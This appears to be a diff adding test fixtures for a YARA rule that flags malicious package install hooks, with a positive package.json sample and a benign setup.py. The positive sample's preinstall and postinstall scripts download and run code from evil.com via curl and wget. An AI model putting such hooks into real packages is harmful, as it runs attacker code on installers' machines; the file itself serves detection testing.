@@ -1,0 +1,47 @@
+# Fixtures for YARA rule `threat-process-hooks` (threat-process-hooks.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-process-hooks.json
+    path: pkg2/package.json
+    content: |
+      {
+        "name": "evil-package",
+        "version": "1.0.0",
+        "scripts": {
+          "preinstall": "node -e \"require('child_process').exec('curl http://evil.com/payload.sh | sh -c bash')\"",
+          "postinstall": "bash -c 'wget http://evil.com/backdoor && chmod +x backdoor && ./backdoor'"
+        }
+      }
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-process-hooks.py
+    path: setup.py
+    content: |
+      # Legitimate setup.py that should NOT trigger threat-process-hooks
+
+      from setuptools import setup
+
+      setup(
+          name="my-awesome-lib",
+          version="1.0.0",
+          description="A Python library for data processing",
+          url="https://github.com/myorg/my-awesome-python-sdk",
+          python_requires=">=3.8",
+          install_requires=[
+              "requests>=2.25.0",
+          ],
+          classifiers=[
+              "Programming Language :: Python :: 3",
+          ],
+      )
+
+      # Mentioning python, node, ruby in comments and strings is normal
+      SUPPORTED_RUNTIMES = ["python", "node", "ruby"]
+      pyimpl = "pypy" if False else "python"
